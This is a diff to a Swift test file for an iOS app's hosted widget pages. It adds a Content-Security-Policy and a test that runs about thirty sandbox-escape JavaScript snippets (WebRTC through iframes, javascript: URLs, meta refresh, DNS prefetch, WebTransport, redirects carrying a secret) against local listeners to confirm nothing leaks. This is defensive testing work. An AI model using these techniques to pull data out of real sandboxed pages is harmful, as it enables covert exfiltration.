@@ -173,10 +173,12 @@ final class HostedWidgetPagesTests: XCTestCase {
         window.layoutIfNeeded()
     }
 
-    /// What the server writes into a page's start when it stores it.
+    /// What the server writes into a page's start when it stores it: with
+    /// `policy: false` only the app's own means hold the page.
     private static let start = #"<!doctype html><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">"#
+    private static let policy = #"<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'unsafe-inline' 'wasm-unsafe-eval' data: blob:; style-src 'self' 'unsafe-inline' data: blob:; img-src 'self' data: blob:; font-src data: blob:; media-src data: blob:; connect-src 'self' data: blob:; worker-src blob:; form-action 'none'; base-uri 'self'">"#
 
-    private func widget(_ page: String, style: String?, version: String = "1", height: String = "medium", titled: Bool = false) throws -> Widget {
+    private func widget(_ page: String, style: String?, version: String = "1", height: String = "medium", titled: Bool = false, policy: Bool = true) throws -> Widget {
         let html = #"{"type":"html","props":{"file":"media/0","title":"World clock","height":"\#(height)"}}"#
         let card = titled
             ? #""card":{"type":"box","props":{"role":"card","gap":"blocks"},"children":["title","page"]},"title":{"type":"text","props":{"role":"title","spans":[{"text":"Clock"}]}}"#
@@ -184,7 +186,7 @@ final class HostedWidgetPagesTests: XCTestCase {
         var served: [String: JSONValue] = [
             "id": .string("clock"), "name": .string("Clock"), "version": .string(version),
             "render": try JSONValue.decode(Data(#"{"genuiRender":1,"root":"card","elements":{\#(card),"page":\#(html)}}"#.utf8)),
-            "pages": .array([.object(["file": .string("media/0"), "digest": .string(server.put(Self.start + page)), "mimeType": .string("text/html"), "size": .number(1)])]),
+            "pages": .array([.object(["file": .string("media/0"), "digest": .string(server.put(Self.start + (policy ? Self.policy : "") + page)), "mimeType": .string("text/html"), "size": .number(1)])]),
         ]
         if let style { served["pageStyle"] = .string(style) }
         return try XCTUnwrap(Widget.read(.object(served)))
@@ -280,7 +282,7 @@ final class HostedWidgetPagesTests: XCTestCase {
         let block = block()
         var opened: [GenUIAction] = []
         // No policy of its own: what holds it is the app's.
-        show(try widget("<a id=a href='https://example.com/x' style='position:absolute;inset:0'>x</a>", style: server.put(try Self.styles("one"))), in: block)
+        show(try widget("<a id=a href='https://example.com/x' style='position:absolute;inset:0'>x</a>", style: server.put(try Self.styles("one")), policy: false), in: block)
         block.interaction.onAction = { _, action in opened.append(action) }
         let (_, web) = try await drawn(block)
         let own = web.url
@@ -328,7 +330,130 @@ final class HostedWidgetPagesTests: XCTestCase {
         guard HostedFinger.available else { return }
         try await HostedFinger.tap(at: block.convert(CGPoint(x: 150, y: 100), to: window), in: window)
         try await until("a finger's tap opens the link") { opened == [.open("https://example.com/x")] }
+        _ = try await run("document.getElementById('a').target = '_blank'; document.getElementById('a').href = 'https://example.com/y'", in: web)
+        try await HostedFinger.tap(at: block.convert(CGPoint(x: 150, y: 100), to: window), in: window)
+        try await until("one for a window of its own too") { opened.last == .open("https://example.com/y") }
         XCTAssertEqual(web.url, own)
+    }
+
+    // MARK: Ways out that no policy or proxy covers
+
+    /// What hears a page that gets out: connections and datagrams on this
+    /// phone's loopback, and names looked up (a `.local` one is asked aloud).
+    private final class Ears: @unchecked Sendable {
+        let tcp = Heard(), udp = Heard()
+        private let connections: NWListener, datagrams: NWListener
+        private let names: Int32
+        private let lock = NSLock()
+        private var spoken = ""
+
+        init() throws {
+            connections = try NWListener(using: .tcp, on: .any)
+            datagrams = try NWListener(using: .udp, on: .any)
+            connections.newConnectionHandler = { [tcp] in tcp.add(); $0.cancel() }
+            datagrams.newConnectionHandler = { [udp] in udp.add(); $0.cancel() }
+            connections.start(queue: .main)
+            datagrams.start(queue: .main)
+            names = socket(AF_INET, SOCK_DGRAM, 0)
+            var yes: Int32 = 1
+            setsockopt(names, SOL_SOCKET, SO_REUSEADDR, &yes, 4)
+            setsockopt(names, SOL_SOCKET, SO_REUSEPORT, &yes, 4)
+            var address = sockaddr_in()
+            address.sin_len = UInt8(MemoryLayout<sockaddr_in>.size)
+            address.sin_family = sa_family_t(AF_INET)
+            address.sin_port = in_port_t(5353).bigEndian
+            let bound = withUnsafePointer(to: &address) { $0.withMemoryRebound(to: sockaddr.self, capacity: 1) { bind(names, $0, socklen_t(MemoryLayout<sockaddr_in>.size)) } }
+            var group = ip_mreq(imr_multiaddr: in_addr(s_addr: inet_addr("224.0.0.251")), imr_interface: in_addr(s_addr: 0))
+            let joined = setsockopt(names, IPPROTO_IP, IP_ADD_MEMBERSHIP, &group, socklen_t(MemoryLayout<ip_mreq>.size))
+            _ = (bound, joined)
+            _ = fcntl(names, F_SETFL, O_NONBLOCK)
+        }
+
+        var isListening: Bool { (connections.port?.rawValue ?? 0) > 0 && (datagrams.port?.rawValue ?? 0) > 0 }
+        var tcpPlace: String { "127.0.0.1:\(connections.port!.rawValue)" }
+        var udpPlace: String { "127.0.0.1:\(datagrams.port!.rawValue)" }
+
+        /// Whether anything asked for `name`.local since this began.
+        func heard(_ name: String) -> Bool {
+            var buffer = [UInt8](repeating: 0, count: 9000)
+            while true {
+                let count = recv(names, &buffer, buffer.count, 0)
+                guard count > 0 else { break }
+                spoken += String(decoding: buffer[..<count].map { (33...126).contains($0) ? $0 : 32 }, as: UTF8.self).lowercased()
+            }
+            return spoken.contains(name)
+        }
+        func close() { connections.cancel(); datagrams.cancel(); Darwin.close(names) }
+    }
+
+    func testNoFrameLinkOrPeerConnectionCarriesAnythingOut() async throws {
+        // In a plain web view each of these but a few is heard; the last ones leave or replace the page.
+        let ways: [(String, String)] = [
+            ("rtc", "rtc(window)"),
+            ("rtc-blank", "const f = document.createElement('iframe'); document.body.append(f); rtc(f.contentWindow)"),
+            ("rtc-blank-late", "const f = document.createElement('iframe'); document.body.append(f); await wait(400); rtc(f.contentWindow)"),
+            ("rtc-srcdoc", "const f = document.createElement('iframe'); f.srcdoc = '<p>x'; document.body.append(f); await wait(400); rtc(f.contentWindow)"),
+            ("rtc-inner", "document.body.insertAdjacentHTML('beforeend', '<iframe></iframe>'); rtc(document.querySelector('iframe').contentWindow)"),
+            ("rtc-frames", "document.body.insertAdjacentHTML('beforeend', '<iframe></iframe>'); rtc(window[0])"),
+            ("rtc-blob", "const f = document.createElement('iframe'); f.src = URL.createObjectURL(new Blob(['<script>(' + rtc + ')(window)<\\/script>'], {type: 'text/html'})); document.body.append(f); await wait(400)"),
+            ("rtc-js", "const f = document.createElement('iframe'); f.src = 'javascript:(' + rtc + ')(window)'; document.body.append(f); await wait(400)"),
+            ("rtc-object", "const f = document.createElement('object'); f.data = 'about:blank'; document.body.append(f); await wait(400); rtc(f.contentWindow)"),
+            ("rtc-shadow", "const h = document.createElement('div'); document.body.append(h); const r = h.attachShadow({mode: 'open'}); r.innerHTML = '<iframe></iframe>'; rtc(r.firstChild.contentWindow)"),
+            ("rtc-parser", "const d = new DOMParser().parseFromString('<iframe></iframe>', 'text/html'); const f = document.adoptNode(d.body.firstChild); document.body.append(f); rtc(f.contentWindow)"),
+            ("rtc-refused", "const f = document.createElement('iframe'); f.src = 'http://@tcp/'; document.body.append(f); rtc(f.contentWindow)"),
+            ("rtc-srcdoc-now", "const f = document.createElement('iframe'); f.srcdoc = '<p>'; document.body.append(f); rtc(f.contentWindow)"),
+            ("rtc-srcdoc-own", "const f = document.createElement('iframe'); f.srcdoc = '<script>(' + rtc + ')(window)<\\/script>'; document.body.append(f); await wait(400)"),
+            ("rtc-named", "const f = document.createElement('iframe'); f.name = 'n'; f.srcdoc = 'x'; document.body.append(f); await wait(300); rtc(window.open('', 'n') || window.n)"),
+            ("rtc-js-inner", "window.rtc = rtc; document.body.insertAdjacentHTML('beforeend', '<iframe src=\"javascript:parent.rtc(window)\"></iframe>'); await wait(400)"),
+            ("rtc-js-late", "const f = document.createElement('iframe'); document.body.append(f); await wait(100); f.src = 'javascript:(' + rtc + ')(window)'; await wait(400)"),
+            ("rtc-js-link", "const f = document.createElement('iframe'); f.name = 'm'; f.srcdoc = 'x'; document.body.append(f); const a = document.createElement('a'); a.target = 'm'; a.href = 'javascript:(' + rtc + ')(window)'; document.body.append(a); a.click(); await wait(400)"),
+            ("rtc-embed", "const f = document.createElement('embed'); f.src = 'javascript:(' + rtc + ')(window)'; document.body.append(f); await wait(400)"),
+            ("rtc-svg", "const f = document.createElement('object'); f.type = 'image/svg+xml'; f.data = 'data:image/svg+xml,<svg xmlns=\"http://www.w3.org/2000/svg\"/>'; document.body.append(f); await wait(400); rtc(f.contentWindow || f.contentDocument.defaultView)"),
+            ("rtc-frameset", "const h = document.createElement('html'); h.innerHTML = '<frameset><frame></frameset>'; const f = h.querySelector('frame') || document.createElement('frame'); f.src = 'http://@tcp/'; document.body.append(f); rtc(f.contentWindow || window[0])"),
+            ("rtc-worker", "const w = new Worker(URL.createObjectURL(new Blob(['postMessage(typeof RTCPeerConnection)']))); const t = await new Promise((ok, no) => { w.onmessage = e => ok(e.data); w.onerror = no; }); if (t !== 'undefined') throw 'worker has ' + t"),
+            ("rtc-written", "document.open(); document.write('<p>x'); document.close(); rtc(window)"),
+            ("location", "location.href = 'http://@tcp/?secret'"),
+            ("location-frame", "const f = document.createElement('iframe'); document.body.append(f); f.contentWindow.location = 'http://@tcp/?secret'"),
+            ("location-top", "const f = document.createElement('iframe'); document.body.append(f); f.contentWindow.eval(\"top.location = 'http://@tcp/?secret'\")"),
+            ("refresh", "const m = document.createElement('meta'); m.httpEquiv = 'refresh'; m.content = '0;url=http://@tcp/?secret'; document.head.append(m)"),
+            ("preconnect", "const l = document.createElement('link'); l.rel = 'preconnect'; l.href = 'http://@tcp'; document.head.append(l)"),
+            ("prefetch", "const l = document.createElement('link'); l.rel = 'prefetch'; l.href = 'http://@tcp/x'; document.head.append(l)"),
+            ("dns", "const l = document.createElement('link'); l.rel = 'dns-prefetch'; l.href = 'http://@name.local'; document.head.append(l)"),
+            ("dns-inner", "document.body.insertAdjacentHTML('beforeend', '<link rel=dns-prefetch href=//@name.local>')"),
+            ("dns-preconnect", "const l = document.createElement('link'); l.rel = 'preconnect'; l.href = 'http://@name.local'; document.head.append(l)"),
+            ("transport", "new WebTransport('https://@udp/')"),
+        ]
+        let tools = """
+        function rtc(w) { const c = new w.RTCPeerConnection({ iceServers: [{ urls: 'stun:@udp' }, { urls: 'turn:@tcp?transport=tcp', username: 'u', credential: 'c' }] }); c.createDataChannel('x'); c.createOffer().then(o => c.setLocalDescription(o)); (w.kept = w.kept || []).push(c); }
+        const wait = ms => new Promise(ok => setTimeout(ok, ms));
+        """
+        let host = "h\(UInt32.random(in: 0...(.max)))"
+        func script(_ some: [(String, String)], _ ears: Ears) -> String {
+            (tools + "const said = [];\n" + some.map { "try { await (async () => { \($0.1) })(); said.push('\($0.0): ran') } catch (e) { said.push('\($0.0): ' + e) }" }.joined(separator: "\n") + "\nreturn said.join('\\n')")
+                .replacingOccurrences(of: "@tcp", with: ears.tcpPlace).replacingOccurrences(of: "@udp", with: ears.udpPlace).replacingOccurrences(of: "@name", with: host)
+        }
+
+        let ears = try Ears()
+        defer { ears.close() }
+        try await until("they listen") { ears.isListening }
+        let block = block()
+        show(try widget("<p>x", style: server.put(try Self.styles("one")), policy: false), in: block)
+        let (_, web) = try await drawn(block)
+        let said = try await run(script(ways, ears), in: web)
+        XCTAssertEqual(said.split(separator: "\n").count, ways.count, said)
+        try await Task.sleep(for: .seconds(3))
+        XCTAssertEqual(ears.tcp.count, 0, said)
+        XCTAssertEqual(ears.udp.count, 0, said)
+        XCTAssertFalse(ears.heard(host), "a name was looked up")
+        block.removeFromSuperview()
+
+        // The same ears hear a plain web view do three of them.
+        let plain = WKWebView(frame: CGRect(x: 20, y: 80, width: 300, height: 200))
+        screen.scroll.addSubview(plain)
+        plain.loadHTMLString("<!doctype html><title>plain</title><p>x", baseURL: URL(string: "http://localhost/"))
+        try await until("loaded") { plain.title == "plain" }
+        _ = try await run(script(ways.filter { ["rtc-srcdoc", "preconnect", "dns"].contains($0.0) }, ears), in: plain)
+        try await until("they hear") { ears.tcp.count > 0 && ears.udp.count > 0 && ears.heard(host) }
     }
 
     // MARK: Files and styles
@@ -427,7 +552,6 @@ final class HostedWidgetPagesTests: XCTestCase {
         screen.scroll.contentOffset.y = 0
         try await until("it is back") { web.window != nil }
         let ticks = Int(try await run("return ticks", in: web)) ?? 0
-        print("PAGE ticks after 3 s off screen: \(ticks)")
         XCTAssertLessThan(ticks, 120, "150 more had it gone on")
         try await until("it goes on") { (Int((try? await run("return ticks", in: web)) ?? "") ?? 0) > ticks + 5 }
     }
